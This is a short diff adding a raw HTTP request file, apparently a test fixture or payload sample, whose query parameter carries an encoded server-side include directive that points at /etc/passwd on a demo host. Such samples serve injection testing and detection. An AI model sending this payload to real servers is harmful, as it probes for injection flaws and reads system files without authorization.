@@ -1,0 +1,4 @@
+GET /a?input=\u003C!--%23fsize%20file%3D\u0022/etc/passwd\u0022--\u003E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
